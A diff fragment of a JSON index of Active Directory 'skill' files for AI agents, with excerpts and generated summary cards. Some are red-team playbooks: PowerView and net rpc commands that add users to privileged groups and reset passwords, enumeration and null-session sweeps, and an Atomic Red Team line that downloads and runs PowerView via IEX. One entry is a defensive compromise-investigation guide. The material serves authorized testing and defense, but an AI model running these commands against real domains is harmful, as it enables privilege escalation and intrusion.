p=(a)-[r:AddKeyCredentialLink|AllowedToAct]->(b)\nWHERE a.owned = true RETURN p LIMIT 50\n```\nPrioritize reversible, low-impact targets first. Treat Tier-0 groups, domain root, DC computer objects, GPOs, ADCS templates, and identity-sync accounts as high risk.\n---\n## Phase 4 — AddMember / GenericWrite on Group\nUse the smallest possible membership proof; avoid Domain Admins unless explicitly required.\n```powershell\n. .\\PowerView.ps1\n$Group = '<TARGET_GROUP>'; $User = '<OPERATOR_USER>'\nGet-DomainGroupMember -Identity $Group | Select MemberName,MemberSID |\n  Tee-Object prestate\\group_members_before.txt\nAdd-DomainGroupMember -Identity $Group -Members $User -Verbose\nGet-DomainGroupMember -Identity $Group | Select MemberName,MemberSID |\n  Tee-Object evidence\\group_members_after_add.txt\nRemove-DomainGroupMember -Identity $Group -Members $User -Verbose\nGet-DomainGroupMember -Identity $Group | Select MemberName,MemberSID |\n  Tee-Object cleanup\\group_members_after_remove.txt\n```\n```bash\nnet rpc group members \"<GROUP_NAME>\" -U '<DOMAIN>/<USER>%<PASSWORD>' -S <DC_FQDN> | tee prestate/group_members_before.txt\nnet rpc group addmem \"<GROUP_NAME>\" '<USER_TO_ADD>' -U '<DOMAIN>/<USER>%<PASSWORD>' -S <DC_FQDN>\nnet rpc group delmem \"<GROUP_NAME>\" '<USER_TO_ADD>' -U '<DOMAIN>/<USER>%<PASSWORD>' -S <DC_FQDN>\n```\n---\n## Phase 5 — ForceChangePassword / GenericAll on User\nPassword reset is disruptive and should normally be limited to a designated test account or maintenance window.\n```powershell\n. .\\PowerView.ps1\n$TargetUser = '<TARGET_USER>'\nGet-DomainUser -Identity $TargetUser -Properties pwdLastSet,lastLogonTimestamp,servicePrincipalName,userAccountControl |\n  Tee-Object prestate\\user_before_password_reset.txt\n$NewPass = ConvertTo-SecureString '<APPROVED_TEMP_PASSWORD>' -AsPlainText -Force\nSet-DomainUserPassword -Identity $TargetUser -AccountPassword $NewPass -Verbose\nGet-DomainUser -Identity $TargetUser -Properties pwd",
+      "card": null
+    },
+    {
+      "skill_path": "library/ad-attacks/ad-compromise-dfir--performing-active-directory-compromise-investigation/SKILL.md",
+      "blob_sha": "803d75f191e382c0039671baf98eebe765d39a1d",
+      "source_url": "https://github.com/aels/redcat/blob/987a32c5349949850df8d54b13032355fde71d92/library/ad-attacks/ad-compromise-dfir--performing-active-directory-compromise-investigation/SKILL.md",
+      "fetched_at": "2026-12-10T16:55:23.319Z",
+      "generated_at": null,
+      "model": null,
+      "status": "failed",
+      "last_error": "Skill card failed schema or evidence validation",
+      "card_prompt_version": "skill_card_v1",
+      "frontmatter": {
+        "name": "performing-active-directory-compromise-investigation",
+        "description": "Investigate Active Directory compromise by analyzing authentication logs,"
+      },
+      "excerpt": "---\nname: performing-active-directory-compromise-investigation\ndescription: Investigate Active Directory compromise by analyzing authentication logs,\n  replication metadata, Group Policy changes, and Kerberos ticket anomalies to identify\n  attacker persistence and lateral movement paths.\ndomain: cybersecurity\nsubdomain: incident-response\ntags:\n- active-directory\n- compromise-investigation\n- identity-forensics\n- kerberos\n- lateral-movement\n- dfir\n- ntds-dit\n- golden-ticket\nmitre_attack:\n- T1486\n- T1490\n- T1070\n- T1078\n- T1021\nversion: '1.0'\nauthor: mahipal\nlicense: Apache-2.0\nd3fend_techniques:\n- Application Protocol Command Analysis\n- Network Isolation\n- Network Traffic Analysis\n- Client-server Payload Profiling\n- Platform Monitoring\nnist_csf:\n- RS.MA-01\n- RS.MA-02\n- RS.AN-03\n- RC.RP-01\n---\n\n# Performing Active Directory Compromise Investigation\n\n> Before concluding a path is impossible, search first: web search, writeups, PoC/exploit repos, CVE/NVD, vendor docs — and your own knowledge of the technology. Record what you searched and what you found; only then may a hypothesis be deferred or killed.\n\n## Overview\n\nActive Directory (AD) compromise investigation is a critical incident response capability that focuses on identifying how attackers gained access to domain services, what persistence mechanisms they established, and the scope of credential compromise. Since 88% of breaches involve compromised credentials (Verizon 2025 DBIR), AD is the primary target for enterprise-wide attacks. Investigators must analyze NTDS.dit database integrity, Kerberos ticket-granting activity, Group Policy modifications, replication metadata, and privileged group membership changes to reconstruct the attack chain and determine full compromise scope.\n\n\n## When to Use\n\n- When conducting security assessments that involve performing active directory compromise investigation\n- When following incident response procedures for related security events\n- When performing scheduled security testing or auditing activities\n- When validating security controls through hands-on testing\n\n## Prerequisites\n\n- Familiarity with incident response concepts and tools\n- Access to a test or lab environment for safe execution\n- Python 3.8+ with required dependencies installed\n- Appropriate authorization for any testing activities\n\n## Key Investigation Areas\n\n### 1. NTDS.dit Database Analysis\n\nThe NTDS.dit file is the core Active Directory credential database containing all password hashes for domain accounts. Attackers commonly exfiltrate this file using tools like ntdsutil, secretsdump.py, or DCSync attacks via Mimikatz.\n\n**Detection indicators:**\n- Event ID 4662: Access to directory service objects with replication permissions\n- Event ID 4742: Computer account modifications on domain controllers\n- Volume Shadow Copy creation on domain controllers (Event ID 8222)\n- Unusual ntdsutil.exe or vssadmin.exe execution\n- Replication traffic from non-DC sources (DCSync detection)\n\n### 2. Kerberos Attack Detection\n\n**Golden Ticket indicators:**\n- TGT tickets with abnormally long lifetimes (default is 10 hours)\n- Event ID 4769 with encryption type 0x17 (RC4) instead of AES\n- TGT issued without corresponding Event ID 4768 (AS-REQ)\n- Kerberos tickets referencing non-existent or disabled accounts\n\n**Silver Ticket indicators:**\n- Service tickets without corresponding TGT requests\n- Event ID 4769 with unusual service names\n- Tickets with forged PAC data\n\n**Kerberoasting indicators:**\n- High volume of Event ID 4769 for service accounts\n- RC4 encryption requests for accounts that support AES\n- Requests from workstations not normally accessing those services\n\n### 3. Group Policy Abuse\n\n- GPO modifications granting new privileges (Event ID 5136)\n- Scheduled task deployment via GPO\n- Software installation policies added to domain\n- Login script modifications\n- Registry-based policy changes for persistence\n\n### 4. Privileged Group Enumeration\n\nTrack modifications to these critical groups:\n- Domain Admins, Enterprise Admins, Schema Admins\n- Account Operators, Backup Operators\n- DnsAdmins (can execute arbitrary DLLs on DCs)\n- Group Policy Creator Owners\n- Protected Users group membership changes\n\n### 5. Trust Relationship Analysis\n\n- New forest/domain trusts created (Event ID 4706)\n- SID History injection for privilege escalation\n- Trust ticket forgery indicators\n- Cross-domain authentication anomalies\n\n## Investigation Methodology\n\n### Phase 1: Scoping and Evidence Collection\n```\n1. Identify potentially compromised domain controllers\n2. Collect Security, System, Directory Service event logs\n3. Extract AD replication metadata using repadmin\n4. Capture ntdsutil snapshots for offline analysis\n5. Collect DNS server logs and zone transfer records\n6. Export Group Policy Object configurations\n7. Document current privileged group memberships\n```\n\n### Phase 2: Authentication Log Analysis\n```\n1. Parse Event ID 4624/4625 for logon patterns\n2. Identify pass-the-hash indicators (Event ID 4624 Type 3 with NTLM)\n3. Analyze Event ID 4768/4769/4771 for Kerberos anomalies\n4. Review Event ID 4776 for NTLM authentication failures\n5. Cross-reference logon events with known compromised accounts\n6. Map lateral movement paths through authentication chains\n```\n\n### Phase 3: Persistence and Backdoor Detection\n```\n1. Enumerate AdminSDHolder ACL modifications\n2. Check for SID History abuse on accounts\n3. Verify krbtgt account password age\n4. Audit DSRM password configuration\n5. Check for skeleton key malware indicators\n6. Review AD Certificate Services for rogue certificates\n7. Validate DNS records for poisoning\n```\n\n### Phase 4: Remediation Planning\n```\n1. Double-rotate krbtgt password (wait replication between rotations)\n2. Reset all compromised account passwords\n3. Remove unauthorized privileged group members\n4. Revoke rogue certificates if AD CS compromised\n5. Rebuild domain controllers from clean media if needed\n6. Implement tiered administration model\n7. Enable Protected Users group for privileged accounts\n```\n\n## Critical Event IDs for AD Investigation\n\n| Event ID | Source | Description |\n|----------|--------|-------------|\n| 4624 | Security | Successful logon |\n| 4625 | Security | Failed logon |\n| 4648 | Security | Explicit credential logon |\n| 4662 | Security | Operation on AD object |\n| 4768 | Security | Kerberos TGT requested |\n| 4769 | Security | Kerberos service ticket requested |\n| 4771 | Security | Kerberos pre-authentication failed |\n| 4776 | Security | NTLM credential validation |\n| 5136 | Security | Directory object modified |\n| 5137 | Security | Directory object created |\n| 4706 | Security | Trust created |\n| 4707 | Security | Trust removed |\n| 4742 | Security | Computer account changed |\n| 8222 | System | Shadow copy created |\n\n## Tools for AD Investigation\n\n| Tool | Purpose |\n|------|---------|\n| **BloodHound** | Attack path mapping and privilege escalation analysis |\n| **Pingcastle** | AD security assessment and risk scoring |\n| **Purple Knight** | AD vulnerability scanning by Semperis |\n| **ADRecon** | Active Directory data gathering |\n| **Mimikatz** | Credential extraction and Kerberos analysis |\n| **Impacket** | DCSync detection and NTLM relay analysis |\n| **Velociraptor** | Remote forensic artifact collection |\n| **Timeline Explorer** | Event log timeline analysis |\n\n## MITRE ATT&CK Mapping\n\n| Technique | ID | Relevance |\n|-----------|----|-----------|\n| DCSync | T1003.006 | NTDS.dit credential extraction |\n| Golden Ticket | T1558.001 | Kerberos TGT forgery |\n| Silver Ticket | T1558.002 | Service ticket forgery |\n| Kerberoasting | T1558.003 | Service account hash extraction |\n| Pass-the-Hash | T1550.002 | NTLM hash reuse |\n| Group Policy Modification | T1484.001 | Persistence via GPO |\n| Account Manipulation | T1098 | Privileged group changes |\n| SID-History Injection | T1134.005 | Privilege escalation |\n\n## References\n\n- [CISA: Detecting and Mitigating Active Directory Compromises](https://www.cisa.gov/resources-tool",
+      "card": null
+    },
+    {
+      "skill_path": "library/ad-attacks/ad-discovery-enum--t1069.002_domain-groups/SKILL.md",
+      "blob_sha": "60e57be1970b318093e55a9807a21a90894dfaa1",
+      "source_url": "https://github.com/aels/redcat/blob/987a32c5349949850df8d54b13032355fde71d92/library/ad-attacks/ad-discovery-enum--t1069.002_domain-groups/SKILL.md",
+      "fetched_at": "2026-12-10T16:55:23.319Z",
+      "generated_at": "2026-12-10T16:55:23.319Z",
+      "model": "deepseek-flash",
+      "status": "ok",
+      "last_error": null,
+      "card_prompt_version": "skill_card_v1",
+      "frontmatter": {
+        "name": "T1069.002_domain-groups",
+        "description": "Adversaries may attempt to find domain-level groups and permission settings."
+      },
+      "excerpt": "---\nname: \"T1069.002_domain-groups\"\ndescription: \"Adversaries may attempt to find domain-level groups and permission settings.\"\ncategory: \"information-gathering\"\nversion: \"18.1\"\nauthor: \"cyberstrike-official\"\ntags:\n  - mitre-attack\n  - enterprise\n  - t1069.002\n  - discovery\n  - linux\n  - macos\n  - windows\n  - sub-technique\ntechnique_id: \"T1069.002\"\ntactic: \"discovery\"\nall_tactics:\n  - discovery\nplatforms:\n  - Linux\n  - macOS\n  - Windows\nmitre_url: \"https://attack.mitre.org/techniques/T1069/002\"\ntech_stack:\n  - linux\n  - macos\n  - windows\ncwe_ids:\n  - CWE-200\nchains_with:\n  - T1069\n  - T1069.001\n  - T1069.003\nprerequisites:\n  - T1069\nseverity_boost:\n  T1069: \"Chain with T1069 for deeper attack path\"\n  T1069.001: \"Chain with T1069.001 for deeper attack path\"\n  T1069.003: \"Chain with T1069.003 for deeper attack path\"\n---\n\n# T1069.002 Domain Groups\n\n> Before concluding a path is impossible, search first: web search, writeups, PoC/exploit repos, CVE/NVD, vendor docs — and your own knowledge of the technology. Record what you searched and what you found; only then may a hypothesis be deferred or killed.\n\n> **Sub-technique of:** T1069\n\n## High-Level Description\n\nAdversaries may attempt to find domain-level groups and permission settings. The knowledge of domain-level permission groups can help adversaries determine which groups exist and which users belong to a particular group. Adversaries may use this information to determine which users have elevated permissions, such as domain administrators.\n\nCommands such as <code>net group /domain</code> of the Net utility, <code>dscacheutil -q group</code> on macOS, and <code>ldapsearch</code> on Linux can list domain-level groups.\n\n## Kill Chain Phase\n\n- Discovery (TA0007)\n\n**Platforms:** Linux, macOS, Windows\n\n## What to Check\n\n- [ ] Identify if Domain Groups technique is applicable to target environment\n- [ ] Check Linux systems for indicators of Domain Groups\n- [ ] Check macOS systems for indicators of Domain Groups\n- [ ] Check Windows systems for indicators of Domain Groups\n- [ ] Assess detection coverage (1 detection strategies)\n\n## How to Test\n\n### Atomic Red Team Tests\n\nThe following tests are from [Atomic Red Team](https://github.com/redcanaryco/atomic-red-team) and provide actionable ways to test this technique:\n\n### Atomic Test 1: Basic Permission Groups Discovery Windows (Domain)\n\nBasic Permission Groups Discovery for Windows. This test will display some errors if run on a computer not connected to a domain. Upon execution, domain\ninformation will be displayed.\n\n**Supported Platforms:** windows\n\n```cmd\nnet localgroup\nnet group /domain\nnet group \"enterprise admins\" /domain\nnet group \"domain admins\" /domain\n```\n\n### Atomic Test 2: Permission Groups Discovery PowerShell (Domain)\n\nPermission Groups Discovery utilizing PowerShell. This test will display some errors if run on a computer not connected to a domain. Upon execution, domain\ninformation will be displayed.\n\n**Supported Platforms:** windows\n\n```powershell\nget-ADPrincipalGroupMembership #{user} | select name\n```\n\n### Atomic Test 3: Elevated group enumeration using net group (Domain)\n\nRuns \"net group\" command including command aliases and loose typing to simulate enumeration/discovery of high value domain groups. This\ntest will display some errors if run on a computer not connected to a domain. Upon execution, domain information will be displayed.\n\n**Supported Platforms:** windows\n\n```cmd\nnet groups \"Account Operators\" /domain\nnet groups \"Exchange Organization Management\" /domain\nnet group \"BUILTIN\\Backup Operators\" /domain\nnet group \"Domain Admins\" /domain\n```\n\n### Atomic Test 4: Find machines where user has local admin access (PowerView)\n\nFind machines where user has local admin access (PowerView). Upon execution, progress and info about each host in the domain being scanned will be displayed.\n\n**Supported Platforms:** windows\n\n```powershell\n[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12\nIEX (IWR 'https://raw.githubusercontent.com/PowerShellMafia/PowerSploit/f94a5d298a1b4c5dfb1f30a246d9c73d13b22888/Recon/PowerView.ps1' -UseBasicParsing); Find-LocalAdminAccess -Verbose\n```\n\n### Atomic Test 5: Find local admins on all machines in domain (PowerView)\n\nEnumerates members of the local Administrators groups across all machines in the domain. Upon execution, information about each machine will be displayed.\n\n**Supported Platforms:** windows\n\n```powershell\n[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12\nIEX (IWR 'https://raw.githubusercontent.com/PowerShellMafia/PowerSploit/f94a5d298a1b4c5dfb1f30a246d9c73d13b22888/Recon/PowerView.ps1' -UseBasicParsing); Invoke-EnumerateLocalAdmin  -Verbose\n```\n\n### Manual Testing\n\nIf Atomic Red Team tests are not applicable, manually verify the technique by:\n\n1. **Identify Attack Surface**: Determine if the target environment is susceptible to Domain Groups by examining the target platforms (Linux, macOS, Windows).\n\n2. **Assess Existing Defenses**: Review whether mitigations for T1069.002 are in place. If defenses are absent or misconfigured, this technique may be exploitable.\n\n3. **Execute Test**: Use tools and methods described in the MITRE ATT&CK page and external references below.\n\n## Remediation Guide\n\nNo specific mitigations documented for this technique.\n\n## Detection\n\n### Behavioral Detection of Domain Group Discovery\n\n## Risk Assessment\n\n| Finding                            | Severity | Impact    |\n| ---------------------------------- | -------- | --------- |\n| Domain Groups technique applicable | Low      | Discovery |\n\n## CWE Categories\n\n| CWE ID  | Title                             |\n| ------- | --------------------------------- |\n| CWE-200 | Exposure of Sensitive Information |\n\n## References\n\n- [Atomic Red Team - T1069.002](https://github.com/redcanaryco/atomic-red-team/tree/master/atomics/T1069.002)\n- [MITRE ATT&CK - T1069.002](https://attack.mitre.org/techniques/T1069/002)\n",
+      "card": {
+        "title_zh": "域组发现检测技能",
+        "purpose_zh": "围绕 MITRE ATT&CK T1069.002 域组发现技术，提供检查清单、Atomic Red Team 测试命令、手工验证步骤与检测建议，用于评估目标环境中域级组与权限枚举行为。",
+        "does": [
+          "说明域组发现技术原理及可用的枚举命令",
+          "给出针对 Linux、macOS、Windows 的检查清单",
+          "列出 Atomic Red Team 的 5 个测试用例及命令",
+          "提供手工验证的攻击面识别、防御评估、执行测试步骤",
+          "给出行为检测方向与风险评级表",
+          "引用 MITRE ATT&CK 与 Atomic Red Team 参考链接"
+        ],
+        "inputs": [
+          "目标环境平台（Linux、macOS、Windows）",
+          "Atomic Red Team 测试参数（如用户变量）"
+        ],
+        "outputs": [
+          "检查清单结果",
+          "测试执行后显示的域信息",
+          "风险评级与检测覆盖评估"
+        ],
+        "scenarios": [
+          "红队评估域环境中的组与权限枚举面",
+          "蓝队核对域组发现行为的检测覆盖",
+          "安全测试人员按 Atomic 测试复现该技术"
+        ],
+        "prerequisites": [
+          "需先具备 T1069 父技术背景",
+          "测试需在已加入域的环境中进行，否则会报错"
+        ],
+        "limits": [
+          "原文未记录具体缓解措施",
+          "检测部分仅标题，无具体检测规则内容",
+          "部分测试依赖外部 PowerView 脚本下载"
+        ],
+        "hosts": [
+          "未说明"
+        ],
+        "risk_flags": [
+          "shell",
+          "network"
+        ],
+        "tags": [
+          "安全",
+          "调研"
+        ],
+        "evidence": [
+          {
+            "field": "purpose_zh",
+            "quote": "Adversaries may attempt to find domain-level groups and permission settings."
+          },
+          {
+            "field": "does",
+            "quote": "Commands such as <code>net group /domain</code> of the Net utility, <code>dscacheutil -q group</code> on macOS, and <code>ldapsearch</code> on Linux can list domain-level groups."
+          },
+          {
+            "field": "does",
+            "quote": "- [ ] Check Linux systems for indicators of Domain Groups"
+          },
+          {
+            "field": "does",
+            "quote": "The following tests are from [Atomic Red Team](https://github.com/redcanaryco/atomic-red-team) and provide actionable ways to test this technique:"
+          },
+          {
+            "field": "does",
+            "quote": "1. **Identify Attack Surface**: Determine if the target environment is susceptible to Domain Groups by examining the target platforms (Linux, macOS, Windows)."
+          },
+          {
+            "field": "does",
+            "quote": "### Behavioral Detection of Domain Group Discovery"
+          },
+          {
+            "field": "prerequisites",
+            "quote": "- T1069"
+          },
+          {
+            "field": "prerequisites",
+            "quote": "This test will display some errors if run on a computer not connected to a domain."
+          },
+          {
+            "field": "limits",
+            "quote": "No specific mitigations documented for this technique."
+          },
+          {
+            "field": "risk_flags",
+            "quote": "net group /domain"
+          },
+          {
+            "field": "risk_flags",
+            "quote": "IEX (IWR 'https://raw.githubusercontent.com/PowerShellMafia/PowerSploit/f94a5d298a1b4c5dfb1f30a246d9c73d13b22888/Recon/PowerView.ps1' -UseBasicParsing); Find-LocalAdminAccess -Verbose"
+          },
+          {
+            "field": "hosts",
+            "quote": "**Platforms:** Linux, macOS, Windows"
+          }
+        ]
+      },
+      "input_format": "excerpt_only_v1"
+    },
+    {
+      "skill_path": "library/ad-attacks/ad-enum--ad-methodology-enum/SKILL.md",
+      "blob_sha": "8a7be66945d6c0818e265b31bdab6df1947c529a",
+      "source_url": "https://github.com/aels/redcat/blob/987a32c5349949850df8d54b13032355fde71d92/library/ad-attacks/ad-enum--ad-methodology-enum/SKILL.md",
+      "fetched_at": "2026-12-10T16:55:23.319Z",
+      "generated_at": null,
+      "model": null,
+      "status": "failed",
+      "last_error": "Skill card failed schema or evidence validation",
+      "card_prompt_version": "skill_card_v1",
+      "frontmatter": {
+        "name": "ad-methodology-enum",
+        "description": "Master Active Directory enumeration methodology for authorized internal assessments. Entry point for domain discovery, DNS/Kerberos/LDAP checks, authenticated and unauthenticated object enumeration, users/groups/computers, SPNs, shares, GPOs, trusts, privileged groups, safe evidence, and routing to specialized AD skills. Triggers: active directory enum, AD methodology, domain enumeration, ldap enum, kerberos enum, users groups computers GPO shares, SPNs, trusts, privileged groups, BloodHound rou"
+      },
+      "excerpt": "---\nname: ad-methodology-enum\ndescription: >\n  Master Active Directory enumeration methodology for authorized internal\n  assessments. Entry point for domain discovery, DNS/Kerberos/LDAP checks,\n  authenticated and unauthenticated object enumeration, users/groups/computers,\n  SPNs, shares, GPOs, trusts, privileged groups, safe evidence, and routing to\n  specialized AD skills.\n  Triggers: active directory enum, AD methodology, domain enumeration, ldap enum,\n  kerberos enum, users groups computers GPO shares, SPNs, trusts, privileged\n  groups, BloodHound routing, internal AD assessment.\nversion: 1.0.0\naction_class: active_attack\ngate_required: soft\nmaturity_level: practical_v1\nreview_status: peer_reviewed\n---\n# Active Directory Enumeration Methodology\n\n> Before concluding a path is impossible, search first: web search, writeups, PoC/exploit repos, CVE/NVD, vendor docs — and your own knowledge of the technology. Record what you searched and what you found; only then may a hypothesis be deferred or killed.\n\n## Philosophy\nActive Directory work is an evidence-routing problem. Your first job is not to \"get DA\"; it is to identify the domain, validate protocol posture, map objects and privilege relationships, then route into the right specialist workflow.\n\nDefault posture:\n1. **Authorized internal assessments only.** Confirm RoE, testing window, source IP/VPN, and credential handling.\n2. **Enumerate before exploiting.** DNS, Kerberos, LDAP, SMB, GPO, trusts, and groups usually reveal the shortest path.\n3. **Non-destructive by default.** Read-only LDAP/SYSVOL/SMB enumeration first. No spraying, poisoning, relay, ticket extraction, DCSync, or persistence here.\n4. **Evidence beats volume.** Save command, timestamp, source host, target DC, bind identity, and minimal output proving the condition.\n\nThis skill owns domain entry, safe enumeration, and routing. Deep exploitation lives in sibling `ad-*` skills.\n\n---\n\n## Phase 0 — Scope, Workspace, and Evidence Model\n```bash\nmkdir -p ad-enum/{nmap,ldap,smb,dns,kerberos,gpo,bloodhound,evidence}\ncat > ad-enum/evidence/scope.txt <<'EOF'\nEngagement: <CLIENT>\nWindow/source: <YYYY-MM-DD HH:MM TZ> / <VPN_IP>\nAuthorized targets: <CIDR/FQDN>\nAllowed creds: <none|DOMAIN\\\\user|user@domain>\nOut-of-scope actions: <spray|relay|ticket|DCSync|writes|other>\nEOF\n```\nEvidence rules:\n- Save raw output, then derive notes/CSVs; never overwrite originals.\n- Redact passwords, hashes, tickets, private keys, LAPS values, and recovery keys.\n- Mark findings as **unauthenticated**, **low-priv authenticated**, or **privileged**.\n- If a tool prints a secret, stop, secure the artifact, and escalate handling.\n\n---\n\n## Phase 1 — Find DCs and Naming Context\n\nDC signals: DNS(53), Kerberos(88/464), RPC(135), LDAP(389/636), SMB(445), GC(3268/3269), WinRM(5985/5986), ADWS(9389).\n```bash\nnmap -sV -sC -n -Pn -p53,88,135,139,389,445,464,593,636,3268,3269,5985,5986,9389 \\\n  -oA ad-enum/nmap/dc_services <DC_OR_CIDR>\n\nnetexec smb <CIDR_OR_DC> --generate-hosts-file ad-enum/smb/hosts.generated\nnetexec smb <DC_IP_OR_FQDN> | tee ad-enum/smb/dc_smb_banner.txt\n\nnslookup -type=SRV _ldap._tcp.dc._msdcs.<domain.local> <DNS_SERVER>\nnslookup -type=SRV _kerberos._tcp.<domain.local> <DNS_SERVER>\nldapsearch -x -H ldap://<DC_IP>:389 -s base -b '' \\\n  defaultNamingContext dnsHostName rootDomainNamingContext supportedLDAPVersion \\\n  | tee ad-enum/ldap/rootdse.txt\n```\nCapture: domain FQDN, NetBIOS name, forest root, DC hostnames/IPs, sites, and base DN (`DC=corp,DC=local`).\n\n---\n\n## Phase 2 — DNS and Kerberos Hygiene\n\nKerberos needs correct names and time. Use FQDNs; IP literals commonly fall back to NTLM.\n```bash\ncat /etc/resolv.conf\nntpdate -q <DC_IP> || chronyc sources -v\n\nfor r in A AAAA NS SOA MX TXT; do dig @<DNS_SERVER> <domain.local> $r +short; done\nfor srv in _ldap._tcp _kerberos._tcp _kpasswd._tcp _gc._tcp; do\n  dig @<DNS_SERVER> ${srv}.<domain.local> SRV +short\ndone | tee ad-enum/dns/srv_records.txt\n\n# Zone transfer should fail; success is a finding\nfor ns in $(dig @<DNS_SERVER> <domain.local> NS +short); do\n  dig @$ns <domain.local> AXFR | tee ad-enum/dns/axfr_$ns.txt\ndone\n```\nRed flags: AXFR allowed, stale host records, exposed AD-integrated DNS write paths, and inconsistent DC/DNS naming.\n\n---\n\n## Phase 3 — Unauthenticated Enumeration\n\nKeep unauthenticated checks read-only and rate-limited.\n\n### LDAP anonymous/null bind\n```bash\nldapsearch -x -H ldap://<DC_FQDN> -s base -b '' '*' '+' | tee ad-enum/ldap/anon_rootdse.txt\nldapsearch -x -H ldap://<DC_FQDN> -D '' -w '' -b '<BASE_DN>' '(objectClass=*)' \\\n  sAMAccountName objectClass memberOf | tee ad-enum/ldap/anon_subtree.txt\nnetexec ldap <DC_FQDN> -u '' -p '' --query '(sAMAccountName=*)' '' \\\n  | tee ad-enum/ldap/nxc_null_users.txt\n```\n### SMB null/guest\n```bash\nsmbclient -L //<DC_FQDN>/ -U '%' -m SMB3 | tee ad-enum/smb/null_smbclient.txt\nsmbmap -H <DC_FQDN> -u '' -p '' -P 445 | tee ad-enum/smb/null_smbmap.txt\nnetexec smb <DC_FQDN> -u '' -p '' --shares | tee ad-enum/smb/null_shares.txt\nnetexec smb <DC_FQDN> -u 'guest' -p '' --shares | tee ad-enum/smb/guest_shares.txt\n```\nIf user validation is explicitly in scope, use low-rate Kerberos validation only (`kerbrute userenum` or Nmap `krb5-enum-users`) against a client-approved list. Stop if anonymous LDAP/SMB returns users, groups, shares, or policy; preserve it and write it up. Do not pivot into spraying or relay here.\n\n---\n\n## Phase 4 — Protocol Security Posture Checks\n\nThese checks decide whether later relay/coercion paths are viable; they are not exploitation.\n```bash\n# SMB signing posture; signing:False on members is relay-relevant\nnetexec smb <CIDR> | tee ad-enum/smb/signing_posture.txt\n\n# LDAP signing/channel-binding summary from DCs\nnetexec ldap <DC_FQDN> | tee ad-enum/ldap/signing_channel_binding.txt\n\n# LDAPS availability and certificate identity\nopenssl s_client -connect <DC_FQDN>:636 -showcerts </dev/null 2>/dev/null \\\n  | openssl x509 -noout -subject -issuer -dates -ext subjectAltName \\\n  | tee ad-enum/ldap/ldaps_cert.txt\n```\nRouting signals:\n- SMB signing disabled or LDAP signing/channel binding weak → `ad-ntlm-relay-coercion`.\n- SPN-bearing user accounts / legacy RC4 → `ad-kerberoasting`.\n- Enterprise CA or certificate templates → `adcs-abuse`.\n\n---\n\n## Phase 5 — Authenticated LDAP Baseline\n\nWith approved low-privileged credentials, enumerate read-only. Prefer LDAPS or Kerberos/GSSAPI where available.\n```bash\nldapdomaindump <DC_FQDN> -u '<DOMAIN>\\\\<user>' -p '<password>' \\\n  --no-json --no-grep -o ad-enum/ldap/ldapdomaindump\n\nldapsearch -x -H ldap://<DC_FQDN> -D '<DOMAIN>\\\\<user>' -w '<password>' \\\n  -b '<BASE_DN>' '(objectClass=domainDNS)' name objectSid ms-DS-MachineAccountQuota \\\n  | tee ad-enum/ldap/domain_attrs.txt\n\nldapsearch -x -H ldap://<DC_FQDN> -D '<DOMAIN>\\\\<user>' -w '<password>' \\\n  -b '<BASE_DN>' '(&(objectCategory=person)(objectClass=user))' \\\n  sAMAccountName userPrincipalName memberOf adminCount userAccountControl pwdLastSet lastLogonTimestamp servicePrincipalName description \\\n  | tee ad-enum/ldap/users.ldif\n```\nWindows-native / PowerView equivalents:\n```powershell\nwhoami /all; nltest /dsgetdc:<domain.local>; net user /domain\nImport-Module .\\PowerView.ps1\nGet-Domain; Get-DomainController | select Name,IPAddress,SiteName,OperatingSystem\nGet-DomainPolicyData | select -Expand SystemAccess\nGet-DomainUser -Properties samaccountname,memberof,admincount,useraccountcontrol,pwdlastset,lastlogontimestamp,serviceprincipalname,description\nGet-DomainGroup -Properties samaccountname,member,admincount\nGet-DomainComputer -Properties dnshostname,operatingsystem,lastlogontimestamp,useraccountcontrol,serviceprincipalname\n```\nCapture: password/lockout policy, machine-account quota, functional level, DC OS versions, stale accounts, sensitive descriptions/comments, high-value groups, and service accounts.\n\n---\n\n## Phase 6 — Users, Groups, Computers, and SPNs\n\nTurn raw LDAP into targetable lists without taking secrets.\n```bash\nawk '/sAMAccountName: /{print $2}' ad-en",
+      "card": null
+    },
+    {
+      "skill_path": "library/ad-attacks/ad-methodology--active-directory-technique/SKILL.md",
+      "blob_sha": "fe40fa46dcb218271d1b685344d25b3c7ed154a2",
+      "source_url": "https://github.com/aels/redcat/blob/987a32c5349949850df8d54b13032355fde71d92/library/ad-attacks/ad-methodology--active-directory-technique/SKILL.md",
+      "fetched_at": "2026-12-10T16:55:23.319Z",
+      "generated_at": "2026-12-10T16:55:23.319Z",
+      "model": "deepseek-flash",
+      "status": "ok",
+      "last_error": null,
+      "card_prompt_version": "skill_card_v1",
+      "frontmatter": {
+        "name": "active-directory-technique",
+        "description": "Auth assessment: AD decision support; LDAP/SMB/Kerberos, BloodHound graph, ADCS, NTLM relay risk, ACL/trust paths, evidence-first routing."
+      },
+      "excerpt": "---\nname: active-directory-technique\ndescription: \"Auth assessment: AD decision support; LDAP/SMB/Kerberos, BloodHound graph, ADCS, NTLM relay risk, ACL/trust paths, evidence-first routing.\"\nlicense: MIT\ncompatibility: \"Windows Active Directory environments; domain auth context required for most phases.\"\nmetadata:\n  author: AeonDave\n  version: \"2.0\"\n  category: offensive-techniques\n  language: multi\n---\n\n# Active Directory Technique\n\n> Before concluding a path is impossible, search first: web search, writeups, PoC/exploit repos, CVE/NVD, vendor docs — and your own knowledge of the technology. Record what you searched and what you found; only then may a hypothesis be deferred or killed.\n\nGoal: move from **domain foothold or low-privilege credential to domain dominance** via the shortest confirmed path.\n\n## When this technique applies\n\n- Shell or credential on a domain-joined host (from post-exploit-technique).\n- Valid domain user credential (from phishing, spray, NTLM relay, or credential harvest).\n- Network access to DC ports (88/Kerberos, 389/LDAP, 445/SMB, 636/LDAPS).\n- Red team / pentest requiring AD attack path documentation.\n- Need to validate ACL-based privilege paths such as `GenericAll`, `WriteDacl`, `WriteOwner`, or `GenericWrite`.\n\n## Boundary with other skills\n\n- **Input from `post-exploit-technique`**: shell on domain host, harvested NTLM hash or plaintext.\n- **Input from `network-technique` §Case E**: NTLM relay setup (Responder + ntlmrelayx).\n- **Recon phase**: use `recon-technique` for initial attack surface mapping; this skill assumes you are inside the domain.\n- **Cracking**: NTLM/Kerberos hashes from this skill → `cracking-technique` for offline cracking.\n- **Lateral movement tooling**: `network-technique` §Case D/H for proxychains, crackmapexec basics.\n\n## Initial triage\n\nBefore taking action, classify the starting point and choose the shortest low-noise path.\n\n- **Starting state**: do you have a shell on a domain host, a 